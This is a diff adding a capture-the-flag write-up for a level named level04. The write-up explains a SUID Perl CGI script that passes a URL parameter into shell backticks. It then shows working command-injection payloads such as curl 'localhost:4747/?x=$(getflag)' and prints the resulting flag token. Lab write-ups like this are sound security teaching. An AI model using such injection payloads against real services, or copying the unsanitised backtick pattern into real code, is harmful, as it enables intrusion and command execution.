@@ -1,0 +1,24 @@
+ls -la => -rwsr-sr-x  1 flag04  level04  level04.pl => s in permissions	SUID bit is set |  Owner is flag04	Script runs as flag04
+
+#!/usr/bin/perl                            => "shebang" : Run this file using the Perl interpreter located at /usr/bin/perl 
+							Perl (Practical Extraction and Report Language) is a programming language created to: Process text and strings easily, 
+							Work with files, Execute system commands, Build scripts quickly
+							Handle networking and web (CGI) tasks
+							
+# localhost:4747					The script is accessible via a web server, It listens on localhost, port 4747 (This tells us we should try accessing it using curl)
+use CGI qw{param};					use CGI => imports the CGI Perl module | qw{param} => means: Import only the param() function from CGI ||| What param() does: Reads HTTP GET or POST parameters, Example:
+
+								http://localhost:4747/?x=hello
+
+								param("x")  # returns "hello"
+
+print "Content-type: text/html\n\n";     => Sends an HTTP header
+sub x {					 => 
+  $y = $_[0];				 => Function arguments are stored in an array called $_
+  print `echo $y 2>&1`;			 => Backticks: 'command' (Execute command in a shell, Capture command output, Return output as a string)
+}
+x(param("x"));                           => This reads the URL parameter: http://localhost:4747/?x=hello So: param("x") == "hello"
+
+Now let's do a command injection, example curl 'localhost:4747/?x=$(id)' ====> uid=3004(flag04) gid=2004(level04) groups=3004(flag04),1001(flag),2004(level04) 
+
+so to get the flag let's inject the command getflag ===>  curl 'localhost:4747/?x=$(getflag)' =====> Check flag.Here is your token : ne2searoevaevoem4ov4ar8ap
